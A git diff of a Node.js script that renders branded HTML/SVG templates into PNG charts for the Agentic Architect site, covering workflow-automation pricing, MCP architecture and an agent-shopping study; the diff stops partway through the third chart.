@@ -1,12 +1,13 @@
 #!/usr/bin/env node
 /**
- * Generates clean, professional, mobile-readable 2-font architectural diagrams & data charts
- * for agenticarchitect.ai and Substack.
+ * Generates branded Agentic Architect Swiss Editorial Exhibits (2x Retina PNGs)
+ * matching app/globals.css & components/nav.tsx 1:1.
  *
- * Design Spec (enforced permanently):
- * - STRICTLY 2 fonts: Inter (sans) + JetBrains Mono (numbers/code)
- * - Big readable text: Headline 40-44px, labels 20-26px, body >= 17px
- * - Concise, scannable, generous whitespace, zero cartoon mascots, zero 3D filler
+ * Brand Spec:
+ * - Signature AA monogram SVG + emerald masthead notch (#0D6E52) + 1px Swiss hairline rules
+ * - Strictly 2 fonts: Plus Jakarta Sans + JetBrains Mono
+ * - Real data plots, sharp 0px orthogonal architecture schematics, and Swiss hairline tables
+ * - ZERO rounded pastel SaaS cards, ZERO pill badges, ZERO drop shadows, ZERO cartoons
  */
 import fs from 'node:fs'
 import path from 'node:path'
@@ -18,669 +19,881 @@ const ROOT = path.resolve(__dirname, '..')
 const OUT_DIR = path.join(ROOT, 'public', 'images', 'charts')
 const CHROME_BIN = process.env.CHROME_BIN || '/usr/bin/google-chrome'
 
-function shellHtml({ kicker, title, subtitle, bodyHtml, footerRight = 'agenticarchitect.ai', height = 780 }) {
+const AA_LOGO = `<svg width="26" height="26" viewBox="0 0 32 32" fill="none">
+  <rect x="1.5" y="1.5" width="29" height="29" stroke="#0C0F14" stroke-width="2.2"/>
+  <path d="M7.5 23.5L13 8.5L18.5 23.5" stroke="#0C0F14" stroke-width="2.4" stroke-linejoin="miter"/>
+  <path d="M14.5 23.5L20 8.5L25.5 23.5" stroke="#0D6E52" stroke-width="2.4" stroke-linejoin="miter"/>
+  <line x1="9.8" y1="18.5" x2="23.2" y2="18.5" stroke="#0C0F14" stroke-width="2"/>
+</svg>`
+
+function swissShell({ exhibit, category, title, subtitle, bodyHtml, source }) {
   return `<!DOCTYPE html>
 <html lang="en">
 <head>
   <meta charset="UTF-8" />
   <link rel="preconnect" href="https://fonts.googleapis.com">
   <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&family=JetBrains+Mono:wght@500;600;700&display=swap" rel="stylesheet">
+  <link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@500;600;700&family=Plus+Jakarta+Sans:wght@400;500;600;700;800&display=swap" rel="stylesheet">
   <style>
     * { box-sizing: border-box; margin: 0; padding: 0; }
     body {
       width: 1400px;
-      height: ${height}px;
+      height: 820px;
       overflow: hidden;
-      background-color: #FAF8F5;
-      background-image: radial-gradient(#E3DDD2 1.25px, transparent 1.25px);
-      background-size: 24px 24px;
-      font-family: 'Inter', -apple-system, BlinkMacSystemFont, sans-serif;
-      color: #1E242B;
-      padding: 40px 56px 32px;
+      background: #F6F7F9;
+      padding: 26px;
+      font-family: 'Plus Jakarta Sans', -apple-system, sans-serif;
+      color: #0C0F14;
+      display: flex;
+    }
+    .sheet {
+      flex: 1;
+      background: #FFFFFF;
+      border: 1.5px solid #D5D9E0;
       display: flex;
       flex-direction: column;
       justify-content: space-between;
+      position: relative;
+      padding: 36px 52px 28px;
     }
-    .kicker {
+    .brand-notch {
+      position: absolute;
+      top: 0;
+      left: 52px;
+      width: 72px;
+      height: 6px;
+      background: #0D6E52;
+    }
+    .masthead {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      padding-bottom: 16px;
+      border-bottom: 1.5px solid #0C0F14;
+    }
+    .brand-left {
+      display: flex;
+      align-items: center;
+      gap: 12px;
+    }
+    .brand-name {
+      font-size: 16px;
+      font-weight: 800;
+      letter-spacing: -0.02em;
+      color: #0C0F14;
+    }
+    .brand-div { color: #B8C0CC; }
+    .exhibit-tag {
       font-family: 'JetBrains Mono', monospace;
-      font-size: 15px;
+      font-size: 13px;
       font-weight: 700;
       letter-spacing: 0.08em;
       text-transform: uppercase;
-      color: #0F766E;
-      margin-bottom: 8px;
+      color: #0D6E52;
     }
+    .brand-right {
+      font-family: 'JetBrains Mono', monospace;
+      font-size: 13px;
+      font-weight: 600;
+      color: #555C69;
+      letter-spacing: 0.02em;
+    }
+    .title-block { margin-top: 22px; }
     h1 {
-      font-size: 42px;
+      font-size: 40px;
       font-weight: 800;
-      letter-spacing: -0.03em;
-      line-height: 1.12;
-      color: #1E242B;
+      letter-spacing: -0.032em;
+      line-height: 1.1;
+      color: #0C0F14;
     }
     .sub {
-      font-size: 20px;
-      color: #4B5563;
+      font-size: 19px;
+      font-weight: 500;
+      color: #555C69;
       margin-top: 8px;
-      line-height: 1.35;
     }
-    .hl-red {
-      background: linear-gradient(180deg, transparent 54%, rgba(252, 165, 165, 0.52) 54%, rgba(252, 165, 165, 0.52) 94%, transparent 94%);
-      padding: 0 6px;
-    }
-    .hl-teal {
-      background: linear-gradient(180deg, transparent 54%, rgba(153, 246, 228, 0.68) 54%, rgba(153, 246, 228, 0.68) 94%, transparent 94%);
-      padding: 0 6px;
-    }
-    .stage {
+    .canvas {
       flex: 1;
       display: flex;
       flex-direction: column;
       justify-content: center;
-      margin: 24px 0 18px;
-    }
-    .card {
-      background: #FFFFFF;
-      border: 2px solid #D8D2C7;
-      border-radius: 14px;
-      padding: 26px 28px;
-      box-shadow: 0 4px 16px rgba(30, 36, 43, 0.04);
-    }
-    .card-teal {
-      background: #F0FDFA;
-      border: 2.2px solid #0F766E;
-      border-radius: 14px;
-      padding: 26px 28px;
-    }
-    .card-red {
-      background: #FEF2F2;
-      border: 2.2px solid #DC2626;
-      border-radius: 14px;
-      padding: 26px 28px;
-    }
-    .card-amber {
-      background: #FFFBEB;
-      border: 2.2px solid #D97706;
-      border-radius: 14px;
-      padding: 26px 28px;
+      margin: 16px 0 12px;
     }
     .mono { font-family: 'JetBrains Mono', monospace; }
-    .pill {
-      display: inline-block;
-      font-family: 'JetBrains Mono', monospace;
-      font-size: 14px;
-      font-weight: 700;
-      padding: 5px 12px;
-      border-radius: 999px;
-      letter-spacing: 0.04em;
-      text-transform: uppercase;
+    .swiss-table {
+      width: 100%;
+      border-collapse: collapse;
     }
-    .pill-teal { background: #CCFBF1; color: #0F766E; }
-    .pill-red { background: #FEE2E2; color: #B91C1C; }
-    .pill-amber { background: #FEF3C7; color: #B45309; }
-    .pill-ink { background: #E5E7EB; color: #1E242B; }
+    .swiss-table th {
+      font-family: 'JetBrains Mono', monospace;
+      font-size: 13px;
+      font-weight: 700;
+      letter-spacing: 0.06em;
+      text-transform: uppercase;
+      color: #555C69;
+      text-align: left;
+      padding: 12px 16px;
+      border-bottom: 2px solid #0C0F14;
+    }
+    .swiss-table td {
+      padding: 20px 16px;
+      font-size: 18px;
+      line-height: 1.4;
+      border-bottom: 1px solid #DCE0E6;
+      vertical-align: top;
+    }
     .footer {
       display: flex;
       justify-content: space-between;
       align-items: center;
-      font-family: 'JetBrains Mono', monospace;
-      font-size: 14px;
-      color: #6B7280;
       padding-top: 14px;
-      border-top: 1.5px solid #E5DFD5;
+      border-top: 1px solid #D5D9E0;
+      font-family: 'JetBrains Mono', monospace;
+      font-size: 13px;
+      color: #555C69;
     }
   </style>
 </head>
 <body>
-  <div>
-    <div class="kicker">${kicker}</div>
-    <h1>${title}</h1>
-    ${subtitle ? `<p class="sub">${subtitle}</p>` : ''}
-  </div>
-  <div class="stage">${bodyHtml}</div>
-  <div class="footer">
-    <span>Agentic Architect · Sophia Stein</span>
-    <span>${footerRight}</span>
+  <div class="sheet">
+    <div class="brand-notch"></div>
+    <div>
+      <div class="masthead">
+        <div class="brand-left">
+          ${AA_LOGO}
+          <span class="brand-name">Agentic Architect</span>
+          <span class="brand-div">/</span>
+          <span class="exhibit-tag">${exhibit} · ${category}</span>
+        </div>
+        <div class="brand-right">SOPHIA STEIN · AGENTICARCHITECT.AI</div>
+      </div>
+      <div class="title-block">
+        <h1>${title}</h1>
+        <p class="sub">${subtitle}</p>
+      </div>
+    </div>
+    <div class="canvas">${bodyHtml}</div>
+    <div class="footer">
+      <span>${source}</span>
+      <span>agenticarchitect.ai</span>
+    </div>
   </div>
 </body>
 </html>`
 }
 
 const CHARTS = [
-  // 1. SAP + n8n: Cost Cliff
+  // 1. SAP + n8n: Cost Crossover Curve (Plotted Line Chart)
   {
     file: 'sap-n8n-cost-cliff.png',
-    height: 760,
-    html: shellHtml({
-      kicker: 'Workflow Economics · 5,000 AI Runs / Month',
-      title: 'Per-step pricing works at 3 steps. It <span class="hl-red">breaks at 20.</span>',
-      subtitle: 'Monthly bill for 5,000 multi-step AI escalations (100,000 total steps with retries)',
-      footerRight: '2026 benchmarks: NodeWave, PricePulse, Layer3Labs · agenticarchitect.ai',
+    html: swissShell({
+      exhibit: 'EXHIBIT 01',
+      category: 'WORKFLOW ECONOMICS',
+      title: 'Per-step billing breaks once AI loops hit 20 steps',
+      subtitle: 'Estimated monthly workflow spend across 0 to 5,000 multi-step AI escalations (20 steps/run)',
+      source: 'Source: 2026 pricing benchmarks (NodeWave, PricePulse, Layer3Labs) · Self-hosted n8n on private VPC',
       bodyHtml: `
-        <div style="display:grid; grid-template-columns:1.25fr 0.9fr; gap:28px; align-items:stretch;">
-          <div class="card" style="display:flex; flex-direction:column; justify-content:space-between; gap:22px;">
-            <div>
-              <div style="display:flex; justify-content:space-between; align-items:baseline; margin-bottom:10px;">
-                <span style="font-size:22px; font-weight:700;">Zapier <span style="font-weight:500; font-size:17px; color:#6B7280;">· Per action step</span></span>
-                <span class="mono" style="font-size:24px; font-weight:700; color:#B91C1C;">$700 to $1,000+/mo</span>
-              </div>
-              <div style="height:48px; width:96%; background:#FEE2E2; border:2.5px solid #B91C1C; border-radius:10px; display:flex; align-items:center; padding:0 18px;">
-                <span class="mono" style="font-size:16px; font-weight:700; color:#7F1D1D;">100,000 metered tasks · shared cloud</span>
-              </div>
-            </div>
+        <svg width="1296" height="390" viewBox="0 0 1296 390">
+          <g stroke="#E4E7EC" stroke-width="1">
+            <line x1="88" y1="30" x2="1040" y2="30" />
+            <line x1="88" y1="97" x2="1040" y2="97" />
+            <line x1="88" y1="165" x2="1040" y2="165" />
+            <line x1="88" y1="232" x2="1040" y2="232" />
+          </g>
+          <line x1="88" y1="300" x2="1040" y2="300" stroke="#0C0F14" stroke-width="2" />
+          <g font-family="JetBrains Mono, monospace" font-size="15" font-weight="600" fill="#555C69" text-anchor="end">
+            <text x="72" y="35">$1,000</text>
+            <text x="72" y="102">$750</text>
+            <text x="72" y="170">$500</text>
+            <text x="72" y="237">$250</text>
+            <text x="72" y="305">$0</text>
+          </g>
+          <polygon points="183,286 1040,42 1040,284 183,286" fill="#C7382A" fill-opacity="0.055" />
+          <line x1="183" y1="24" x2="183" y2="300" stroke="#0C0F14" stroke-width="1.5" stroke-dasharray="5 5" />
+          <rect x="195" y="24" width="352" height="60" fill="#F6F7F9" stroke="#0C0F14" stroke-width="1.2" />
+          <text x="211" y="48" font-family="JetBrains Mono, monospace" font-size="13" font-weight="700" fill="#0C0F14">BREAK-EVEN · ~500 AI RUNS/MO</text>
+          <text x="211" y="71" font-family="Plus Jakarta Sans, sans-serif" font-size="14" font-weight="600" fill="#555C69">Below this, stay on Zapier or Make ($0 to $20)</text>
 
-            <div>
-              <div style="display:flex; justify-content:space-between; align-items:baseline; margin-bottom:10px;">
-                <span style="font-size:22px; font-weight:700;">Make <span style="font-weight:500; font-size:17px; color:#6B7280;">· Per module credit</span></span>
-                <span class="mono" style="font-size:24px; font-weight:700; color:#B45309;">$300 to $500/mo</span>
-              </div>
-              <div style="height:48px; width:54%; background:#FEF3C7; border:2.5px solid #D97706; border-radius:10px; display:flex; align-items:center; padding:0 18px;">
-                <span class="mono" style="font-size:16px; font-weight:700; color:#78350F;">100,000 credits</span>
-              </div>
-            </div>
+          <polyline points="88,298 183,276 374,225 564,171 755,118 1040,42" fill="none" stroke="#C7382A" stroke-width="4" />
+          <circle cx="1040" cy="42" r="6" fill="#C7382A" />
 
-            <div>
-              <div style="display:flex; justify-content:space-between; align-items:baseline; margin-bottom:10px;">
-                <span style="font-size:22px; font-weight:700;">Self-Hosted n8n <span style="font-weight:500; font-size:17px; color:#6B7280;">· Flat VPC rent</span></span>
-                <span class="mono" style="font-size:24px; font-weight:700; color:#0F766E;">$24 to $80/mo</span>
-              </div>
-              <div style="display:flex; align-items:center; gap:18px;">
-                <div style="height:48px; width:16%; background:#0F766E; border-radius:10px; display:flex; align-items:center; justify-content:center;">
-                  <span class="mono" style="font-size:16px; font-weight:700; color:#FFFFFF;">VPC</span>
-                </div>
-                <span style="font-size:18px; font-weight:600; color:#0F766E;">20-step loop = 1 run · data stays private</span>
-              </div>
-            </div>
-          </div>
+          <polyline points="88,299 183,288 374,264 564,238 755,213 1040,180" fill="none" stroke="#8F651D" stroke-width="3.5" stroke-dasharray="9 5" />
+          <circle cx="1040" cy="180" r="5.5" fill="#8F651D" />
 
-          <div style="display:flex; flex-direction:column; gap:20px;">
-            <div class="card-teal" style="flex:1; display:flex; flex-direction:column; justify-content:center; gap:10px;">
-              <span class="pill pill-teal" style="align-self:flex-start;">Stay on Zapier / Make</span>
-              <div style="font-size:24px; font-weight:800; color:#1E242B;">Under 5 steps, low volume</div>
-              <p style="font-size:18px; color:#374151; line-height:1.4;">Simple form-to-Slack alerts on public data cost $0 to $20/mo. Do not self-host.</p>
-            </div>
-            <div class="card-red" style="flex:1; display:flex; flex-direction:column; justify-content:center; gap:10px;">
-              <span class="pill pill-red" style="align-self:flex-start;">Move to Private VPC</span>
-              <div style="font-size:24px; font-weight:800; color:#1E242B;">Multi-step AI loops + retries</div>
-              <p style="font-size:18px; color:#374151; line-height:1.4;">Once volume crosses ~500 AI runs/mo or touches private records, flat VPC wins 10x.</p>
-            </div>
-          </div>
-        </div>
+          <polyline points="88,287 183,287 374,286 564,285 755,284 1040,282" fill="none" stroke="#0D6E52" stroke-width="4.5" />
+          <circle cx="1040" cy="282" r="6.5" fill="#0D6E52" />
+          <circle cx="183" cy="287" r="6" fill="#FFFFFF" stroke="#0C0F14" stroke-width="2.5" />
+
+          <g font-family="Plus Jakarta Sans, sans-serif">
+            <text x="1062" y="38" font-size="20" font-weight="800" fill="#C7382A">Zapier</text>
+            <text x="1062" y="61" font-family="JetBrains Mono, monospace" font-size="16" font-weight="700" fill="#0C0F14">$700 to $1,000+/mo</text>
+            <text x="1062" y="81" font-size="14" font-weight="500" fill="#555C69">Per action step · shared cloud</text>
+
+            <text x="1062" y="174" font-size="20" font-weight="800" fill="#8F651D">Make</text>
+            <text x="1062" y="197" font-family="JetBrains Mono, monospace" font-size="16" font-weight="700" fill="#0C0F14">$300 to $500/mo</text>
+            <text x="1062" y="217" font-size="14" font-weight="500" fill="#555C69">Per module credit · shared cloud</text>
+
+            <text x="1062" y="274" font-size="20" font-weight="800" fill="#0D6E52">Self-Hosted n8n</text>
+            <text x="1062" y="297" font-family="JetBrains Mono, monospace" font-size="16" font-weight="700" fill="#0C0F14">$24 to $80/mo</text>
+            <text x="1062" y="317" font-size="14" font-weight="500" fill="#0D6E52">Flat VPC rent · data stays private</text>
+          </g>
+
+          <g font-family="JetBrains Mono, monospace" font-size="14" font-weight="600" fill="#555C69" text-anchor="middle">
+            <text x="88" y="330">0</text>
+            <text x="278" y="330">1,000</text>
+            <text x="469" y="330">2,000</text>
+            <text x="659" y="330">3,000</text>
+            <text x="850" y="330">4,000</text>
+            <text x="1040" y="330">5,000</text>
+          </g>
+          <text x="564" y="366" font-family="JetBrains Mono, monospace" font-size="13" font-weight="700" fill="#0C0F14" text-anchor="middle" letter-spacing="0.06em">
+            MONTHLY AI ESCALATION RUNS (20 BILLABLE STEPS PER RUN = 100,000 STEPS AT 5K)
+          </text>
+        </svg>
       `,
     }),
   },
 
-  // 2. SAP + n8n: MCP Shift
+  // 2. SAP + n8n: MCP Architectural Shift
   {
     file: 'sap-n8n-mcp-shift.png',
-    height: 700,
-    html: shellHtml({
-      kicker: 'Protocol Shift · Why Connectors Stopped Being a Moat',
-      title: 'MCP replaces <span class="hl-red">M × N middleware</span> with <span class="hl-teal">one open plug</span>',
-      subtitle: '21,000+ public MCP servers and 41% enterprise adoption turned connectors into a commodity',
+    html: swissShell({
+      exhibit: 'EXHIBIT 02',
+      category: 'PROTOCOL ARCHITECTURE',
+      title: 'MCP turns M × N connector middleware into an open commodity',
+      subtitle: 'Once tools speak Model Context Protocol natively, paid connector libraries stop being a moat',
+      source: 'Source: Agentic AI Foundation (Linux Foundation) · 21,000+ public MCP servers, 41% enterprise adoption (2026)',
       bodyHtml: `
-        <div style="display:grid; grid-template-columns:1fr 1fr; gap:28px;">
-          <div class="card" style="display:flex; flex-direction:column; justify-content:space-between; gap:22px;">
-            <span class="pill pill-ink" style="align-self:flex-start;">Before MCP · Paid Middleman</span>
-            <div style="display:flex; align-items:center; justify-content:space-between; gap:12px;">
-              <div style="background:#F3F4F6; border:2px solid #9CA3AF; border-radius:10px; padding:18px 20px; font-size:19px; font-weight:700; text-align:center;">Your AI App</div>
-              <span class="mono" style="font-size:24px; color:#6B7280;">→</span>
-              <div style="background:#FEF2F2; border:2.2px solid #DC2626; border-radius:10px; padding:18px 20px; text-align:center;">
-                <div style="font-size:19px; font-weight:800; color:#B91C1C;">SaaS Glue</div>
-                <div class="mono" style="font-size:14px; color:#991B1B; margin-top:4px;">Per-step tax</div>
-              </div>
-              <span class="mono" style="font-size:24px; color:#6B7280;">→</span>
-              <div style="display:flex; flex-direction:column; gap:8px;">
-                <div class="mono" style="background:#F9FAFB; border:1.8px solid #D1D5DB; border-radius:8px; padding:8px 16px; font-size:16px; font-weight:600;">CRM</div>
-                <div class="mono" style="background:#F9FAFB; border:1.8px solid #D1D5DB; border-radius:8px; padding:8px 16px; font-size:16px; font-weight:600;">Docs</div>
-                <div class="mono" style="background:#F9FAFB; border:1.8px solid #D1D5DB; border-radius:8px; padding:8px 16px; font-size:16px; font-weight:600;">Postgres</div>
-              </div>
-            </div>
-            <div style="font-size:18px; color:#4B5563; border-top:1.5px dashed #E5E7EB; padding-top:16px;">
-              <strong>Trade-off:</strong> Data exits your VPC and every tool call meters a separate fee.
-            </div>
-          </div>
+        <svg width="1296" height="400" viewBox="0 0 1296 400">
+          <!-- LEFT COLUMN: BEFORE MCP -->
+          <text x="0" y="24" font-family="JetBrains Mono, monospace" font-size="14" font-weight="700" fill="#555C69" letter-spacing="0.06em">
+            01 / LEGACY INTEGRATION TAX (M × N)
+          </text>
+          <line x1="0" y1="36" x2="610" y2="36" stroke="#0C0F14" stroke-width="1.5" />
 
-          <div class="card-teal" style="display:flex; flex-direction:column; justify-content:space-between; gap:22px;">
-            <span class="pill pill-teal" style="align-self:flex-start;">With MCP · Open Standard</span>
-            <div style="display:flex; align-items:center; justify-content:space-between; gap:12px;">
-              <div style="background:#FFFFFF; border:2.2px solid #0F766E; border-radius:10px; padding:18px 20px; text-align:center;">
-                <div style="font-size:19px; font-weight:800; color:#1E242B;">VPC Engine</div>
-                <div class="mono" style="font-size:14px; color:#0F766E; margin-top:4px;">n8n or code</div>
-              </div>
-              <span class="mono" style="font-size:24px; color:#0F766E;">→</span>
-              <div style="background:#0F766E; color:#FFFFFF; border-radius:10px; padding:22px 24px; font-size:22px; font-weight:800; text-align:center;">MCP</div>
-              <span class="mono" style="font-size:24px; color:#0F766E;">→</span>
-              <div style="display:flex; flex-direction:column; gap:8px;">
-                <div class="mono" style="background:#FFFFFF; border:1.8px solid #0F766E; border-radius:8px; padding:8px 16px; font-size:16px; font-weight:600;">CRM Server</div>
-                <div class="mono" style="background:#FFFFFF; border:1.8px solid #0F766E; border-radius:8px; padding:8px 16px; font-size:16px; font-weight:600;">VPC DB</div>
-                <div class="mono" style="background:#FFFFFF; border:1.8px solid #0F766E; border-radius:8px; padding:8px 16px; font-size:16px; font-weight:600;">Tickets</div>
-              </div>
-            </div>
-            <div style="font-size:18px; color:#134E4A; border-top:1.5px dashed #99F6E4; padding-top:16px;">
-              <strong>Result:</strong> Zero connector lock-in, flat server cost, data never leaves your cloud.
-            </div>
-          </div>
-        </div>
+          <rect x="0" y="138" width="160" height="96" fill="#F6F7F9" stroke="#0C0F14" stroke-width="1.8" />
+          <text x="80" y="182" font-family="Plus Jakarta Sans, sans-serif" font-size="19" font-weight="800" fill="#0C0F14" text-anchor="middle">AI App</text>
+          <text x="80" y="206" font-family="JetBrains Mono, monospace" font-size="12" fill="#555C69" text-anchor="middle">Client runtime</text>
+
+          <line x1="160" y1="186" x2="210" y2="186" stroke="#C7382A" stroke-width="2.2" />
+          <polygon points="210,186 200,180 200,192" fill="#C7382A" />
+
+          <rect x="214" y="114" width="190" height="144" fill="#FDF2F1" stroke="#C7382A" stroke-width="2" />
+          <text x="309" y="160" font-family="JetBrains Mono, monospace" font-size="12" font-weight="700" fill="#C7382A" text-anchor="middle">MIDDLEMAN</text>
+          <text x="309" y="188" font-family="Plus Jakarta Sans, sans-serif" font-size="20" font-weight="800" fill="#0C0F14" text-anchor="middle">SaaS Glue</text>
+          <text x="309" y="214" font-family="JetBrains Mono, monospace" font-size="12" fill="#C7382A" text-anchor="middle">Per-step billing</text>
+          <text x="309" y="234" font-family="JetBrains Mono, monospace" font-size="12" fill="#555C69" text-anchor="middle">Shared cloud</text>
+
+          <!-- Orthogonal lines to 3 targets -->
+          <path d="M 404 186 L 444 186 M 444 98 L 444 274 M 444 98 L 474 98 M 444 186 L 474 186 M 444 274 L 474 274" fill="none" stroke="#555C69" stroke-width="1.8" />
+          <rect x="476" y="70" width="134" height="56" fill="#FFFFFF" stroke="#0C0F14" stroke-width="1.5" />
+          <text x="543" y="104" font-family="JetBrains Mono, monospace" font-size="15" font-weight="700" fill="#0C0F14" text-anchor="middle">CRM</text>
+          <rect x="476" y="158" width="134" height="56" fill="#FFFFFF" stroke="#0C0F14" stroke-width="1.5" />
+          <text x="543" y="192" font-family="JetBrains Mono, monospace" font-size="15" font-weight="700" fill="#0C0F14" text-anchor="middle">Docs</text>
+          <rect x="476" y="246" width="134" height="56" fill="#FFFFFF" stroke="#0C0F14" stroke-width="1.5" />
+          <text x="543" y="280" font-family="JetBrains Mono, monospace" font-size="15" font-weight="700" fill="#0C0F14" text-anchor="middle">Postgres</text>
+
+          <line x1="0" y1="340" x2="610" y2="340" stroke="#DCE0E6" stroke-width="1.2" />
+          <text x="0" y="370" font-family="Plus Jakarta Sans, sans-serif" font-size="16" font-weight="600" fill="#555C69">
+            10 apps × 50 tools = 500 connectors · data exits your VPC
+          </text>
+
+          <!-- VERTICAL DIVIDER -->
+          <line x1="648" y1="10" x2="648" y2="386" stroke="#DCE0E6" stroke-width="1.5" />
+
+          <!-- RIGHT COLUMN: WITH MCP -->
+          <text x="686" y="24" font-family="JetBrains Mono, monospace" font-size="14" font-weight="700" fill="#0D6E52" letter-spacing="0.06em">
+            02 / OPEN MCP STANDARD INSIDE YOUR VPC (M + N)
+          </text>
+          <line x1="686" y1="36" x2="1296" y2="36" stroke="#0D6E52" stroke-width="1.5" />
+
+          <rect x="686" y="138" width="174" height="96" fill="#F2F9F6" stroke="#0D6E52" stroke-width="2" />
+          <text x="773" y="182" font-family="Plus Jakarta Sans, sans-serif" font-size="19" font-weight="800" fill="#0C0F14" text-anchor="middle">VPC Engine</text>
+          <text x="773" y="206" font-family="JetBrains Mono, monospace" font-size="13" font-weight="700" fill="#0D6E52" text-anchor="middle">n8n or code</text>
+
+          <line x1="860" y1="186" x2="910" y2="186" stroke="#0D6E52" stroke-width="2.5" />
+          <polygon points="910,186 900,180 900,192" fill="#0D6E52" />
+
+          <rect x="914" y="128" width="160" height="116" fill="#0D6E52" />
+          <text x="994" y="176" font-family="JetBrains Mono, monospace" font-size="24" font-weight="700" fill="#FFFFFF" text-anchor="middle">MCP</text>
+          <text x="994" y="204" font-family="JetBrains Mono, monospace" font-size="12" fill="#C4ECE0" text-anchor="middle">Tools · Resources</text>
+          <text x="994" y="222" font-family="JetBrains Mono, monospace" font-size="12" fill="#C4ECE0" text-anchor="middle">Prompts</text>
+
+          <path d="M 1074 186 L 1114 186 M 1114 98 L 1114 274 M 1114 98 L 1144 98 M 1114 186 L 1144 186 M 1114 274 L 1144 274" fill="none" stroke="#0D6E52" stroke-width="2" />
+          <rect x="1146" y="70" width="150" height="56" fill="#FFFFFF" stroke="#0D6E52" stroke-width="1.8" />
+          <text x="1221" y="104" font-family="JetBrains Mono, monospace" font-size="14" font-weight="700" fill="#0C0F14" text-anchor="middle">CRM Server</text>
+          <rect x="1146" y="158" width="150" height="56" fill="#FFFFFF" stroke="#0D6E52" stroke-width="1.8" />
+          <text x="1221" y="192" font-family="JetBrains Mono, monospace" font-size="14" font-weight="700" fill="#0C0F14" text-anchor="middle">VPC DB</text>
+          <rect x="1146" y="246" width="150" height="56" fill="#FFFFFF" stroke="#0D6E52" stroke-width="1.8" />
+          <text x="1221" y="280" font-family="JetBrains Mono, monospace" font-size="14" font-weight="700" fill="#0C0F14" text-anchor="middle">Tickets</text>
+
+          <line x1="686" y1="340" x2="1296" y2="340" stroke="#DCE0E6" stroke-width="1.2" />
+          <text x="686" y="370" font-family="Plus Jakarta Sans, sans-serif" font-size="16" font-weight="700" fill="#0D6E52">
+            Zero connector lock-in · flat server rent · private data stays local
+          </text>
+        </svg>
       `,
     }),
   },
 
-  // 3. How AI Agents Actually Shop: a16z Bar Chart
+  // 3. How AI Agents Actually Shop: a16z Horizontal Bar Plot
   {
     file: 'b2a-shopping-drivers.png',
-    height: 740,
-    html: shellHtml({
-      kicker: 'a16z B2A Study · 11,307 Live Agent Shopping Runs',
-      title: 'Agents buy on <span class="hl-teal">price and reviews</span>. Brand loyalty is <span class="hl-red">under 1%.</span>',
-      subtitle: 'What actually drove purchase decisions when AI agents shopped without human nudges',
-      footerRight: 'Source: a16z Business-to-Agent (B2A) Benchmark · agenticarchitect.ai',
+    html: swissShell({
+      exhibit: 'EXHIBIT 03',
+      category: 'AGENT COMMERCE BENCHMARK',
+      title: 'Shopping agents buy on price and reviews. Brand recall is under 1%.',
+      subtitle: 'Primary decision factors cited across 11,307 live Business-to-Agent (B2A) shopping runs',
+      source: 'Source: Andreessen Horowitz (a16z) & The Prompting Company B2A Study (1,270 prompts across 4 shopping agents)',
       bodyHtml: `
-        <div class="card" style="display:flex; flex-direction:column; gap:26px; padding:34px 36px;">
-          <div style="display:grid; grid-template-columns:280px 1fr 110px; align-items:center; gap:24px;">
-            <span style="font-size:23px; font-weight:700;">Price &amp; Value</span>
-            <div style="height:46px; background:#F3F4F6; border-radius:10px; overflow:hidden;">
-              <div style="height:100%; width:86%; background:#0F766E; border-radius:10px;"></div>
-            </div>
-            <span class="mono" style="font-size:28px; font-weight:800; color:#0F766E; text-align:right;">43%</span>
-          </div>
+        <svg width="1296" height="390" viewBox="0 0 1296 390">
+          <!-- Vertical Reference Gridlines -->
+          <g stroke="#E4E7EC" stroke-width="1">
+            <line x1="510" y1="20" x2="510" y2="320" />
+            <line x1="720" y1="20" x2="720" y2="320" />
+            <line x1="930" y1="20" x2="930" y2="320" />
+            <line x1="1140" y1="20" x2="1140" y2="320" />
+          </g>
+          <!-- Baseline Y-Axis -->
+          <line x1="300" y1="20" x2="300" y2="320" stroke="#0C0F14" stroke-width="2" />
 
-          <div style="display:grid; grid-template-columns:280px 1fr 110px; align-items:center; gap:24px;">
-            <span style="font-size:23px; font-weight:700;">Reviews &amp; Ratings</span>
-            <div style="height:46px; background:#F3F4F6; border-radius:10px; overflow:hidden;">
-              <div style="height:100%; width:60%; background:#0F766E; opacity:0.78; border-radius:10px;"></div>
-            </div>
-            <span class="mono" style="font-size:28px; font-weight:800; color:#0F766E; text-align:right;">30%</span>
-          </div>
+          <!-- Row 1: Price 43% (scale: 1% = 21px -> 43% = 903? wait 50% = 840px -> 1% = 16.8px) -->
+          <!-- 300 to 1140 = 840px = 50% -> 1% = 16.8px -->
+          <text x="280" y="68" font-family="Plus Jakarta Sans, sans-serif" font-size="22" font-weight="700" fill="#0C0F14" text-anchor="end">Price &amp; Value</text>
+          <rect x="300" y="38" width="722" height="44" fill="#0D6E52" />
+          <text x="1038" y="69" font-family="JetBrains Mono, monospace" font-size="26" font-weight="700" fill="#0D6E52">43%</text>
 
-          <div style="display:grid; grid-template-columns:280px 1fr 110px; align-items:center; gap:24px;">
-            <span style="font-size:23px; font-weight:700;">Specs &amp; Availability</span>
-            <div style="height:46px; background:#F3F4F6; border-radius:10px; overflow:hidden;">
-              <div style="height:100%; width:52%; background:#D97706; border-radius:10px;"></div>
-            </div>
-            <span class="mono" style="font-size:28px; font-weight:800; color:#B45309; text-align:right;">26%</span>
-          </div>
+          <!-- Row 2: Reviews 30% -> 504px -->
+          <text x="280" y="144" font-family="Plus Jakarta Sans, sans-serif" font-size="22" font-weight="700" fill="#0C0F14" text-anchor="end">Reviews &amp; Ratings</text>
+          <rect x="300" y="114" width="504" height="44" fill="#0C0F14" />
+          <text x="820" y="145" font-family="JetBrains Mono, monospace" font-size="26" font-weight="700" fill="#0C0F14">30%</text>
 
-          <div style="display:grid; grid-template-columns:280px 1fr 110px; align-items:center; gap:24px;">
-            <span style="font-size:23px; font-weight:700; color:#B91C1C;">Brand Recognition</span>
-            <div style="height:46px; background:#FEF2F2; border:2px dashed #FCA5A5; border-radius:10px; display:flex; align-items:center; padding-left:14px; gap:14px;">
-              <div style="height:26px; width:16px; background:#DC2626; border-radius:4px;"></div>
-              <span style="font-size:18px; font-weight:600; color:#991B1B;">Agents ignore billboards and inspect only ~3 pages</span>
-            </div>
-            <span class="mono" style="font-size:28px; font-weight:800; color:#B91C1C; text-align:right;">&lt;1%</span>
-          </div>
-        </div>
+          <!-- Row 3: Specs 26% -> 437px -->
